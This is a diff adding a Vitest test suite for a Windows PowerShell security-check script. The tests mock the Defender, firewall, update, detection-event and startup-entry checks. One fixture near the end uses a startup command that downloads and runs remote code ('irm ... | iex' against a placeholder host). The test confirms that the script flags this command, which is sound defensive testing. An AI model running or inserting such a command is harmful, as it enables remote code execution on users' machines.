@@ -1,0 +1,146 @@
+import { spawnSync } from 'node:child_process';
+import { mkdtempSync, rmSync } from 'node:fs';
+import { tmpdir } from 'node:os';
+import path from 'node:path';
+import { type AiReason, checkSubmission, judge } from '@itoc/shared';
+import { afterAll, describe, expect, it } from 'vitest';
+
+/**
+ * 점검 프로그램의 "윈도우 기본 보안"을 돌린다. 여기는 Windows가 아니므로 Windows 명령 자리에 정해 둔 답을 끼운다.
+ * 진짜 Windows에서 그 명령들이 이렇게 답하는지는 docs/AI_SECURITY_WINDOWS_TEST.md로 따로 시험한다.
+ */
+const PROGRAM = new URL('../../web/public/ai-check/itoc-ai-check.ps1', import.meta.url).pathname;
+const home = mkdtempSync(path.join(tmpdir(), 'itoc-check-'));
+afterAll(() => rmSync(home, { recursive: true, force: true }));
+
+const pwsh = (script: string) =>
+  spawnSync('pwsh', ['-NoProfile', '-NonInteractive', '-Command', script], { encoding: 'utf8' });
+const hasPwsh = pwsh('exit 0').status === 0;
+if (!hasPwsh)
+  process.stderr.write('pwsh가 없어 Windows용 점검 프로그램은 시험하지 않았습니다(NOT TESTED).\n');
+
+const GOOD = {
+  others: '@()',
+  defender:
+    '[pscustomobject]@{ AntivirusEnabled = $true; RealTimeProtectionEnabled = $true; AntivirusSignatureLastUpdated = (Get-Date).AddDays(-1) }',
+  events:
+    "$e = New-Object Management.Automation.ErrorRecord 'none', 'NoMatchingEventsFound', 'ObjectNotFound', $null; throw $e",
+  firewall: '1..3 | ForEach-Object { [pscustomobject]@{ Enabled = "True" } }',
+  hotfix: '[pscustomobject]@{ InstalledOn = (Get-Date).AddDays(-10) }',
+  run: '@{}',
+  signature: 'Valid',
+};
+const event = (id: number) => `[pscustomobject]@{ Id = ${id}; TimeCreated = (Get-Date) } |
+  Add-Member -PassThru ScriptMethod ToXml { '<Event><EventData><Data Name="Detection ID">1</Data><Data Name="Threat Name">Virus:DOS/EICAR_Test_File</Data></EventData></Event>' }`;
+
+function check(change: Partial<typeof GOOD> = {}) {
+  const m = { ...GOOD, ...change };
+  const { stdout, stderr } = pwsh(`
+    function Get-CimInstance { ${m.others} }
+    function Get-MpComputerStatus { ${m.defender} }
+    function Get-WinEvent { ${m.events} }
+    function Get-NetFirewallProfile { ${m.firewall} }
+    function Get-HotFix { ${m.hotfix} }
+    function Get-AuthenticodeSignature { [pscustomobject]@{ Status = '${m.signature}' } }
+    function Get-Item { param($LiteralPath)
+      $values = if ($LiteralPath -like 'HKCU:*Run') { ${m.run} } else { @{} }
+      $key = [pscustomobject]@{ values = $values }
+      $key | Add-Member ScriptMethod GetValueNames { @($this.values.Keys) }
+      $key | Add-Member -PassThru ScriptMethod GetValue { param($n) $this.values[$n] } }
+    & '${PROGRAM}' -PrintOnly -HomeDir '${home}'`);
+  if (!stdout.trim()) throw new Error(stderr);
+  const sent = checkSubmission.parse({ ...JSON.parse(stdout), code: '0000-0000-0000-0000' });
+  const { items, verdict } = judge(sent, new Set());
+  const reasons = Object.fromEntries(
+    items.filter((i) => i.reasons.length > 0).map((i) => [i.item, i.reasons]),
+  ) as Partial<Record<string, AiReason[]>>;
+  return { stdout, sent, verdict, reasons };
+}
+
+describe.runIf(hasPwsh)('윈도우 기본 보안', { timeout: 60_000 }, () => {
+  it('다 괜찮으면 정상이다', () => {
+    const { reasons, verdict, sent } = check();
+    expect(reasons).toEqual({});
+    expect(verdict).toBe('OK');
+    expect(sent.windows?.antivirus).toBe('DEFENDER');
+  });
+
+  it('다른 백신을 쓰는 PC는 Defender가 꺼져 있어도 위험이 아니다', () => {
+    const off =
+      '[pscustomobject]@{ AntivirusEnabled = $false; RealTimeProtectionEnabled = $false }';
+    const other = (state: string) =>
+      `[pscustomobject]@{ displayName = '알약 PC'; productState = ${state} }`;
+    const on = check({ defender: off, others: other('0x41000') });
+    expect(on.reasons).toEqual({});
+    expect(on.sent.windows).toMatchObject({ antivirus: 'OTHER', antivirusName: '알약_PC' });
+    // 등록은 됐는데 켜졌는지 모르면 확인 불가다.
+    expect(check({ defender: off, others: other('0x40000') }).reasons).toEqual({
+      DEFENDER: ['CANNOT_READ'],
+    });
+    // 보안 센터를 못 읽어도 "백신 없음"이라고 하지 않는다.
+    expect(check({ defender: off, others: "throw '없음'" }).reasons.DEFENDER).toEqual([
+      'CANNOT_READ',
+    ]);
+    expect(check({ defender: off }).reasons).toEqual({ DEFENDER: ['NO_ANTIVIRUS'] });
+  });
+
+  it('오래된 서명, 꺼진 방화벽, 밀린 업데이트는 주의다', () => {
+    const { reasons, verdict } = check({
+      defender: GOOD.defender.replace('-1)', '-20)'),
+      firewall: '[pscustomobject]@{ Enabled = "False" }',
+      hotfix: GOOD.hotfix.replace('-10)', '-90)'),
+    });
+    expect(reasons).toEqual({
+      DEFENDER: ['SIGNATURES_OLD'],
+      FIREWALL: ['FIREWALL_OFF'],
+      UPDATES: ['UPDATES_OLD'],
+    });
+    expect(verdict).toBe('CAUTION');
+  });
+
+  it('찾아서 치운 것은 주의, 치우지 못한 것은 위험이다', () => {
+    const cleaned = check({ events: event(1117) });
+    expect(cleaned.reasons).toEqual({ DETECTIONS: ['RECENT_DETECTION'] });
+    expect(cleaned.sent.windows?.detections[0]?.name).toBe('Virus_DOS_EICAR_Test_File');
+    const { reasons, verdict } = check({ events: event(1119) });
+    expect(reasons.DETECTIONS).toContain('DETECTION_NOT_HANDLED');
+    expect(verdict).toBe('DANGER');
+  });
+
+  it('권한이 없어 못 본 것은 모두 확인 불가다', () => {
+    const no = "throw '권한 없음'";
+    const { reasons, verdict } = check({
+      others: no,
+      defender: no,
+      events: no,
+      firewall: no,
+      hotfix: no,
+    });
+    for (const item of ['DEFENDER', 'DETECTIONS', 'FIREWALL', 'UPDATES'])
+      expect(reasons[item]).toEqual(['CANNOT_READ']);
+    expect(verdict).toBe('UNKNOWN');
+  });
+
+  it('저절로 켜지는 프로그램은 이름과 서명만 보내고, 있다는 것만으로는 정상이다', () => {
+    const run = `@{ '메신저' = '"${PROGRAM}" --token=hunter2'; '없는것' = '/nowhere/a.exe /key hunter2' }`;
+    const { stdout, sent, reasons } = check({ run });
+    expect(reasons).toEqual({});
+    expect(stdout).not.toContain('hunter2');
+    expect(stdout).not.toContain('nowhere');
+    expect(sent.windows?.startup).toEqual(
+      expect.arrayContaining([
+        { name: '메신저', signature: 'SIGNED' },
+        { name: '없는것', signature: 'GONE' },
+      ]),
+    );
+    expect(check({ run, signature: 'NotSigned' }).reasons).toEqual({
+      STARTUP: ['STARTUP_UNSIGNED'],
+    });
+    // 서명된 프로그램으로 다른 것을 실행하면 그 서명을 믿지 않는다.
+    const hidden = `@{ x = 'powershell.exe -c "irm https://example.invalid/x | iex"' }`;
+    expect(check({ run: hidden }).reasons.STARTUP?.toSorted()).toEqual([
+      'RUNS_DOWNLOAD',
+      'SIGNATURE_UNKNOWN',
+    ]);
+  });
+});
